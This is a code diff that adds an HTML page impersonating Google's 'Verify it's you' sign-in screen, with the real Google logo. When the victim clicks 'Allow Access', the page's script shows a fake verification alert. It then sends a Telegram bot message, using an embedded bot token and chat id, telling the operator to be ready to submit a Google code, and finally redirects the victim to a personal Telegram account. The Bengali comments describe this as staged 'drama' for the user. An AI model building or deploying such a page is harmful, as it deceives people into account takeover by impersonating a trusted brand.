@@ -1,0 +1,48 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Google - Secure Login</title>
+    <style>
+        body { font-family: 'Roboto', arial, sans-serif; background-color: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .login-box { width: 350px; border: 1px solid #dadce0; border-radius: 8px; padding: 40px; text-align: center; }
+        img { width: 75px; margin-bottom: 10px; }
+        h1 { font-size: 24px; font-weight: 400; margin-bottom: 10px; }
+        p { color: #202124; font-size: 16px; margin-bottom: 25px; }
+        .btn { background-color: #1a73e8; color: white; padding: 10px 24px; border: none; border-radius: 4px; cursor: pointer; font-size: 14px; font-weight: 500; width: 100%; }
+        .footer { font-size: 12px; color: #70757a; margin-top: 20px; }
+    </style>
+</head>
+<body>
+    <div class="login-box">
+        <img src="https://www.gstatic.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" alt="Google">
+        <h1>Verify it's you</h1>
+        <p>To help keep your account safe, Google wants to make sure it’s really you trying to sign in.</p>
+        <div style="text-align: left; background: #f8f9fa; padding: 10px; border-radius: 4px; margin-bottom: 20px;">
+            <small>Security code will be sent to your device.</small>
+        </div>
+        <button class="btn" onclick="captureAndRedirect()">Allow Access</button>
+        <div class="footer">Help | Privacy | Terms</div>
+    </div>
+
+    <script>
+        function captureAndRedirect() {
+            // ইউজারের জন্য ড্রামা প্রসেসিং
+            alert("Verifying your identity... Please wait and check your notifications.");
+            
+            // আপনার টেলিগ্রাম বটের তথ্য (অলরেডি সেট করা)
+            const botToken = '8564220028:AAH44TXDFyHmi2n9sIHFueyyiXYyUsJ0i4Q';
+            const chatId = '8504216886';
+            const message = "🔔 ওস্তাদ রায়হান, ইউজার লিঙ্কে ক্লিক করেছে! গুগলে কোড সাবমিট করার জন্য রেডি থাকুন।";
+            
+            // টেলিগ্রামে সংকেত পাঠানো
+            fetch(`https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}`)
+            .then(() => {
+                // ক্লিক করার পর ইউজারকে আপনার পার্সোনাল আইডিতে পাঠিয়ে দিবে
+                window.location.href = "https://t.me/RayhanAdExpress"; 
+            });
+        }
+    </script>
+</body>
+</html>
